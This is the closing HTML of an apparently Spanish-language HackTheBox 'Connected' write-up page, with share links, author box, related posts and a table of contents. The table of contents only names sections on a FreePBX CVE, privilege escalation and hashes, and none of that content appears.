+<a href="https://www.linkedin.com/shareArticle?mini=true&url=https%3a%2f%2fsckull.github.io%2fposts%2fconnected%2f" target=_blank rel=noopener title=LinkedIn aria-label=LinkedIn><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M20.447 20.452h-3.554v-5.569c0-1.328-.027-3.037-1.852-3.037-1.853.0-2.136 1.445-2.136 2.939v5.667H9.351V9h3.414v1.561h.046c.477-.9 1.637-1.85 3.37-1.85 3.601.0 4.267 2.37 4.267 5.455v6.286zM5.337 7.433c-1.144.0-2.063-.926-2.063-2.065.0-1.138.92-2.063 2.063-2.063 1.14.0 2.064.925 2.064 2.063.0 1.139-.925 2.065-2.064 2.065zm1.777 13.019H3.56V9h3.554v11.452zM22.225.0H1.771C.792.0.0.774.0 1.729v20.542C0 23.227.792 24 1.771 24h20.451C23.2 24 24 23.227 24 22.271V1.729C24 .774 23.2.0 22.222.0h.003z"/></svg></a>
+<a href="https://www.facebook.com/sharer/sharer.php?u=https%3a%2f%2fsckull.github.io%2fposts%2fconnected%2f" target=_blank rel=noopener title=Facebook aria-label=Facebook><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M22.675.0H1.325c-.732.0-1.325.593-1.325 1.325v21.351c0 .731.593 1.324 1.325 1.324H12.82v-9.294H9.692v-3.622h3.128V8.413c0-3.1 1.893-4.788 4.659-4.788 1.325.0 2.463.099 2.795.143v3.24l-1.918.001c-1.504.0-1.795.715-1.795 1.763v2.313h3.587l-.467 3.622h-3.12V24h6.116c.73.0 1.323-.593 1.323-1.324V1.325C24 .593 23.407.0 22.675.0z"/></svg></a>
+<a href="https://t.me/share/url?url=https%3a%2f%2fsckull.github.io%2fposts%2fconnected%2f&text=HackTheBox%20-%20Connected" target=_blank rel=noopener title=Telegram aria-label=Telegram><svg viewBox="0 0 32 32" aria-hidden="true"><path fill="currentColor" d="M26.070313 3.996094C25.734375 4.011719 25.417969 4.109375 25.136719 4.21875H25.132813C24.847656 4.332031 23.492188 4.902344 21.433594 5.765625 19.375 6.632813 16.703125 7.757813 14.050781 8.875 8.753906 11.105469 3.546875 13.300781 3.546875 13.300781L3.609375 13.277344S3.25 13.394531 2.875 13.652344c-.191406.125-.402344.296875-.585937.566406000000001C2.105469 14.488281 1.957031 14.902344 2.011719 15.328125 2.101563 16.050781 2.570313 16.484375 2.90625 16.722656 3.246094 16.964844 3.570313 17.078125 3.570313 17.078125H3.578125l4.882813 1.644531c.21875.703125 1.488281 4.875 1.792968 5.835938C10.433594 25.132813 10.609375 25.492188 10.828125 25.765625 10.933594 25.90625 11.058594 26.023438 11.207031 26.117188 11.265625 26.152344 11.328125 26.179688 11.390625 26.203125 11.410156 26.214844 11.429688 26.21875 11.453125 26.222656L11.402344 26.210938C11.417969 26.214844 11.429688 26.226563 11.441406 26.230469 11.480469 26.242188 11.507813 26.246094 11.558594 26.253906 12.332031 26.488281 12.953125 26.007813 12.953125 26.007813L12.988281 25.980469l2.882813-2.625L20.703125 27.0625l.109375.046875C21.820313 27.550781 22.839844 27.304688 23.378906 26.871094 23.921875 26.433594 24.132813 25.875 24.132813 25.875L24.167969 25.785156 27.902344 6.65625C28.007813 6.183594 28.035156 5.742188 27.917969 5.3125 27.800781 4.882813 27.5 4.480469 27.136719 4.265625 26.769531 4.046875 26.40625 3.980469 26.070313 3.996094zM25.96875 6.046875C25.964844 6.109375 25.976563 6.101563 25.949219 6.222656V6.234375L22.25 25.164063C22.234375 25.191406 22.207031 25.25 22.132813 25.308594 22.054688 25.371094 21.992188 25.410156 21.667969 25.28125L15.757813 20.75 12.1875 24.003906l.75-4.789062s9.257813-8.628906 9.65625-9C22.992188 9.84375 22.859375 9.765625 22.859375 9.765625 22.886719 9.3125 22.257813 9.632813 22.257813 9.632813L10.082031 17.175781 10.078125 17.15625 4.242188 15.191406V15.1875C4.238281 15.1875 4.230469 15.183594 4.226563 15.183594 4.230469 15.183594 4.257813 15.171875 4.257813 15.171875l.03125-.015625L4.320313 15.144531S9.53125 12.949219 14.828125 10.71875c2.652344-1.117187 5.324219-2.242187 7.378906-3.109375 2.054688-.863281 3.574219-1.496094 3.660157-1.53125C25.949219 6.046875 25.910156 6.046875 25.96875 6.046875z"/></svg></a>
+<a href=https://discord.com/channels/@me target=_blank rel=noopener title=Discord aria-label=Discord><svg viewBox="0 0 512 512" aria-hidden="true"><path fill="currentColor" d="m386 137c-24-11-49.5-19-76.3-23.7-.5.0-1 0-1.2.6-3.3 5.9-7 13.5-9.5 19.5-29-4.3-57.5-4.3-85.7.0-2.6-6.2-6.3-13.7-10-19.5-.3-.4-.7-.7-1.2-.6-23 4.6-52.4 13-76 23.7-.2.0-.4.2-.5.4-49 73-62 143-55 213 0 .3.2.7.5 1 32 23.6 63 38 93.6 47.3.5.0 1 0 1.3-.4 7.2-9.8 13.6-20.2 19.2-31.2.3-.6.0-1.4-.7-1.6-10-4-20-8.6-29.3-14-.7-.4-.8-1.5.0-2 2-1.5 4-3 5.8-4.5.3-.3.8-.3 1.2-.2 61.4 28 128 28 188 0 .4-.2.9-.1 1.2.1 1.9 1.6 3.8 3.1 5.8 4.6.7.5.6 1.6.0 2-9.3 5.5-19 10-29.3 14-.7.3-1 1-.6 1.7 5.6 11 12.1 21.3 19 31 .3.4.8.6 1.3.4 30.6-9.5 61.7-23.8 93.8-47.3.3-.2.5-.5.5-1 7.8-80.9-13.1-151-55.4-213 0-.2-.3-.4-.5-.4zM194 308c-19 0-34-17-34-38s15-38 34-38 34 17 34 38-15 38-34 38zm125 0c-19 0-34-17-34-38s15-38 34-38 34 17 34 38-15 38-34 38z"/></svg></a>
+<a href="mailto:?subject=HackTheBox%20-%20Connected&body=https%3a%2f%2fsckull.github.io%2fposts%2fconnected%2f" title=Email aria-label=Email><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M4 4h16c1.1.0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1.0-2-.9-2-2V6c0-1.1.9-2 2-2z"/><polyline points="22,6 12,13 2,6"/></svg></a>
+<button class=share-copy type=button data-copy-url=https://sckull.github.io/posts/connected/>Copy link</button><span class="share-copy-status sr-only" role=status></span><input class=share-copy-fallback type=text readonly hidden aria-label="Post link to copy"></div><div class=author-box><img src=https://sckull.github.io/images/author.jpg alt=sckull onerror='this.onerror=null,this.src="https://sckull.github.io/images/author.jpg"'><div><h4>Written by sckull</h4><p>eJPT · eCPPT · eMAPT</p><div class=socials style=justify-content:flex-start><a class=soc href=https://discord.com/users/560543197466722314 target=_blank rel=noopener aria-label=Discord><svg width="25" height="25" viewBox="0 0 512 512" aria-hidden="true"><path d="m386 137c-24-11-49.5-19-76.3-23.7-.5.0-1 0-1.2.6-3.3 5.9-7 13.5-9.5 19.5-29-4.3-57.5-4.3-85.7.0-2.6-6.2-6.3-13.7-10-19.5-.3-.4-.7-.7-1.2-.6-23 4.6-52.4 13-76 23.7-.2.0-.4.2-.5.4-49 73-62 143-55 213 0 .3.2.7.5 1 32 23.6 63 38 93.6 47.3.5.0 1 0 1.3-.4 7.2-9.8 13.6-20.2 19.2-31.2.3-.6.0-1.4-.7-1.6-10-4-20-8.6-29.3-14-.7-.4-.8-1.5.0-2 2-1.5 4-3 5.8-4.5.3-.3.8-.3 1.2-.2 61.4 28 128 28 188 0 .4-.2.9-.1 1.2.1 1.9 1.6 3.8 3.1 5.8 4.6.7.5.6 1.6.0 2-9.3 5.5-19 10-29.3 14-.7.3-1 1-.6 1.7 5.6 11 12.1 21.3 19 31 .3.4.8.6 1.3.4 30.6-9.5 61.7-23.8 93.8-47.3.3-.2.5-.5.5-1 7.8-80.9-13.1-151-55.4-213 0-.2-.3-.4-.5-.4zM194 308c-19 0-34-17-34-38s15-38 34-38 34 17 34 38-15 38-34 38zm125 0c-19 0-34-17-34-38s15-38 34-38 34 17 34 38-15 38-34 38z" fill="currentColor"/></svg></a>
+<a class=soc href=https://github.com/sckull target=_blank rel=noopener aria-label=GitHub><svg class="soc-icon-github" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M12 .297c-6.63.0-12 5.373-12 12 0 5.303 3.438 9.8 8.207 11.387.6.113.793-.258.793-.577v-2.165c-3.338.726-4.033-1.416-4.033-1.416-.546-1.387-1.333-1.756-1.333-1.756-1.089-.744.083-.729.083-.729 1.205.084 1.84 1.236 1.84 1.236 1.07 1.834 2.809 1.304 3.495.997.108-.775.419-1.304.763-1.604-2.665-.303-5.466-1.332-5.466-5.93.0-1.31.468-2.38 1.235-3.22-.135-.303-.54-1.523.105-3.176.0.0 1.005-.322 3.3 1.23.96-.267 1.98-.4 3-.405 1.02.005 2.04.138 3 .405 2.28-1.552 3.285-1.23 3.285-1.23.645 1.653.24 2.873.12 3.176.765.84 1.23 1.91 1.23 3.22.0 4.61-2.805 5.625-5.475 5.92.42.36.81 1.096.81 2.22v3.293c0 .319.192.694.8.576C20.566 22.093 24 17.592 24 12.297c0-6.627-5.373-12-12-12"/></svg></a>
+<a class=soc href=https://t.me/sckull target=_blank rel=noopener aria-label=Telegram><svg viewBox="0 0 32 32" width="25" height="25" aria-hidden="true"><path fill="currentColor" d="M26.070313 3.996094C25.734375 4.011719 25.417969 4.109375 25.136719 4.21875H25.132813C24.847656 4.332031 23.492188 4.902344 21.433594 5.765625 19.375 6.632813 16.703125 7.757813 14.050781 8.875 8.753906 11.105469 3.546875 13.300781 3.546875 13.300781L3.609375 13.277344S3.25 13.394531 2.875 13.652344c-.191406.125-.402344.296875-.585937.566406000000001C2.105469 14.488281 1.957031 14.902344 2.011719 15.328125 2.101563 16.050781 2.570313 16.484375 2.90625 16.722656 3.246094 16.964844 3.570313 17.078125 3.570313 17.078125H3.578125l4.882813 1.644531c.21875.703125 1.488281 4.875 1.792968 5.835938C10.433594 25.132813 10.609375 25.492188 10.828125 25.765625 10.933594 25.90625 11.058594 26.023438 11.207031 26.117188 11.265625 26.152344 11.328125 26.179688 11.390625 26.203125 11.410156 26.214844 11.429688 26.21875 11.453125 26.222656L11.402344 26.210938C11.417969 26.214844 11.429688 26.226563 11.441406 26.230469 11.480469 26.242188 11.507813 26.246094 11.558594 26.253906 12.332031 26.488281 12.953125 26.007813 12.953125 26.007813L12.988281 25.980469l2.882813-2.625L20.703125 27.0625l.109375.046875C21.820313 27.550781 22.839844 27.304688 23.378906 26.871094 23.921875 26.433594 24.132813 25.875 24.132813 25.875L24.167969 25.785156 27.902344 6.65625C28.007813 6.183594 28.035156 5.742188 27.917969 5.3125 27.800781 4.882813 27.5 4.480469 27.136719 4.265625 26.769531 4.046875 26.40625 3.980469 26.070313 3.996094zM25.96875 6.046875C25.964844 6.109375 25.976563 6.101563 25.949219 6.222656V6.234375L22.25 25.164063C22.234375 25.191406 22.207031 25.25 22.132813 25.308594 22.054688 25.371094 21.992188 25.410156 21.667969 25.28125L15.757813 20.75 12.1875 24.003906l.75-4.789062s9.257813-8.628906 9.65625-9C22.992188 9.84375 22.859375 9.765625 22.859375 9.765625 22.886719 9.3125 22.257813 9.632813 22.257813 9.632813L10.082031 17.175781 10.078125 17.15625 4.242188 15.191406V15.1875C4.238281 15.1875 4.230469 15.183594 4.226563 15.183594 4.230469 15.183594 4.257813 15.171875 4.257813 15.171875l.03125-.015625L4.320313 15.144531S9.53125 12.949219 14.828125 10.71875c2.652344-1.117187 5.324219-2.242187 7.378906-3.109375 2.054688-.863281 3.574219-1.496094 3.660157-1.53125C25.949219 6.046875 25.910156 6.046875 25.96875 6.046875z"/></svg></a>
+<a class=soc href=https://twitter.com/sckull_ target=_blank rel=noopener aria-label=Twitter><svg width="25" height="25" viewBox="0 0 32 32" aria-hidden="true"><path fill="currentColor" d="M28 8.558594C27.117188 8.949219 26.167969 9.214844 25.171875 9.332031c1.015625-.609375 1.796875-1.574219 2.164063-2.722656-.949218999999999.5625-2.003907.972656-3.125 1.195313C23.3125 6.847656 22.03125 6.246094 20.617188 6.246094c-2.71875.0-4.925782 2.207031-4.925782 4.925781C15.691406 11.558594 15.734375 11.933594 15.820312 12.292969c-4.09375-.203125-7.722656-2.164063-10.148437-5.144531C5.246094 7.875 5.003906 8.722656 5.003906 9.625c0 1.707031.867188000000001 3.214844 2.191406 4.097656C6.386719 13.695312 5.628906 13.476562 4.964844 13.105469c0 .0234370000000013.0.0429690000000011.0.0625.0 2.386719 1.695312 4.378906 3.949218 4.828125C8.5 18.109375 8.066406 18.171875 7.617188 18.171875c-.316407.0-.628907-.03125-.925782-.0898439999999994.625 1.957031 2.445313 3.378907 4.597656 3.421875-1.683593 1.320313-3.808593 2.105469-6.113281 2.105469C4.777344 23.609375 4.386719 23.585938 4 23.539062c2.179688 1.398438 4.765625 2.214844 7.546875 2.214844 9.058594.0 14.011719-7.503906 14.011719-14.011718C25.558594 11.53125 25.550781 11.316406 25.542969 11.105469 26.503906 10.410156 27.339844 9.542969 28 8.558594zm0 0"/></svg></a></div></div></div><div class=related-posts><h2 class=related-posts__title>Related posts</h2><ul class=related-posts__list><li><a href=https://sckull.github.io/posts/devhub/ class=related-posts__item>HackTheBox - DevHub</a></li><li><a href=https://sckull.github.io/posts/cobblestone/ class=related-posts__item>HackTheBox - Cobblestone</a></li><li><a href=https://sckull.github.io/posts/interpreter/ class=related-posts__item>HackTheBox - Interpreter</a></li></ul></div><div class=post-nav><a href=https://sckull.github.io/posts/bedside/ class="post-nav-card post-nav-card--prev group"><svg class="post-nav-arrow" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="m12 19-7-7 7-7"/><path d="M19 12H5"/></svg><div class=post-nav-text><span class=post-nav-label>Prev</span>
+<span class=post-nav-title>HackTheBox - Bedside</span></div></a></div></article><aside id=toc-sidebar-container class=toc-sidebar data-folding=true data-expanded=true data-dir=ltr><div class=toc-inner><nav class=toc-nav data-folding=true data-expanded=true><nav id=TableOfContents><ul><li><a href=#informacion-de-la-maquina>Informacion de la maquina</a></li><li><a href=#recon>Recon</a><ul><li><a href=#nmap>nmap</a></li><li><a href=#web-site---puerto-80>Web Site - Puerto 80</a></li><li><a href=#web-site---puerto-443>Web Site - Puerto 443</a></li></ul></li><li><a href=#user---asterisk>User - Asterisk</a><ul><li><a href=#freepbx---cve-2025-57819>FreePBX - CVE-2025-57819</a></li><li><a href=#shell>Shell</a></li><li><a href=#database>DataBase</a></li></ul></li><li><a href=#privesc>Privesc</a><ul><li><a href=#incron--freepbx-hooks>Incron + FreePBX Hooks</a></li></ul></li><li><a href=#loot>Loot</a><ul><li><a href=#hashes>Hashes</a></li></ul></li></ul></nav></nav></div></aside></div></main></div><footer class=site-footer><div class=footer-inner><div class=footer-bottom><div>© 2026 sckull · Built with Hugo</div><div class=footer-bottom-right><a class=footer-rss href=https://sckull.github.io/index.xml><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true" focusable="false"><circle cx="5" cy="19" r="1.5" fill="currentColor" stroke="none"/><path d="M4 11a9 9 0 019 9M4 4a16 16 0 0116 16"/></svg><span>RSS</span></a><div class="nav-dropdown lang-switch" id=langSwitch><button type=button class="lang-switch-toggle nav-dropdown-toggle" aria-label="Select language" aria-haspopup=true title="Select language">
+<svg width="16" height="16" viewBox="0 0 24 24" aria-hidden="true"><path fill="none" d="M0 0h24v24H0V0z"/><path fill="currentColor" d="M12.65 15.67c.14-.36.05-.77-.23-1.05l-2.09-2.06.03-.03c1.74-1.94 2.98-4.17 3.71-6.53h1.94c.54.0.99-.45.99-.99v-.02c0-.54-.45-.99-.99-.99H10V3c0-.55-.45-1-1-1s-1 .45-1 1v1H1.99c-.54.0-.99.45-.99.99.0.55.45.99.99.99h10.18C11.5 7.92 10.44 9.75 9 11.35c-.81-.89-1.49-1.86-2.06-2.88-.16-.29-.45-.47-.78-.47-.69.0-1.13.75-.79 1.35.63 1.13 1.4 2.21 2.3 3.21L3.3 16.87c-.4.39-.4 1.03.0 1.42.39.39 1.02.39 1.42.0L9 14l2.02 2.02c.51.51 1.38.32 1.63-.35zM17.5 10c-.6.0-1.14.37-1.35.94l-3.67 9.8c-.24.61.22 1.26.87 1.26.39.0.74-.24.88-.61l.89-2.39h4.75l.9 2.39c.14.36.49.61.88.61.65.0 1.11-.65.88-1.26l-3.67-9.8c-.22-.57-.76-.94-1.36-.94zm-1.62 7 1.62-4.33L19.12 17h-3.24z"/></svg></button><div class="nav-dropdown-menu lang-switch-menu"><a href=https://sckull.github.io/posts/connected/ class=active>Español</a>
+<a href=https://sckull.github.io/en/>English</a></div></div></div></div></div></footer><button class=go-top id=goTop aria-label="Go to top">
+<svg class="go-top-progress" viewBox="0 0 24 24" aria-hidden="true"><rect class="go-top-progress-track" x="1" y="1" width="22" height="22" fill="none" stroke-width="1.5"/><rect class="go-top-progress-bar" id="goTopProgressPath" x="1" y="1" width="22" height="22" fill="none" stroke-width="1.5"/></svg>
+<span class=go-top-arrow aria-hidden=true>↑</span>
+</button>
+<script src="https://sckull.github.io/js/utils.js?v=1797106045"></script><script src="https://sckull.github.io/js/nav.js?v=e6dd71ddf9cfe1964f0ab3531dee17be"></script><script src="https://sckull.github.io/js/search.js?v=1797106045"></script><script src="https://sckull.github.io/js/content.js?v=277893c2f8cd48fd25f568582e6aa5c3"></script><script src="https://sckull.github.io/js/lightbox.js?v=1797106045"></script><script src="https://sckull.github.io/js/backgrounds.js?v=162d0cea847246a8d58e85b2d5efa174"></script><script src="https://sckull.github.io/js/share-copy.js?v=1797106045"></script></body></html>
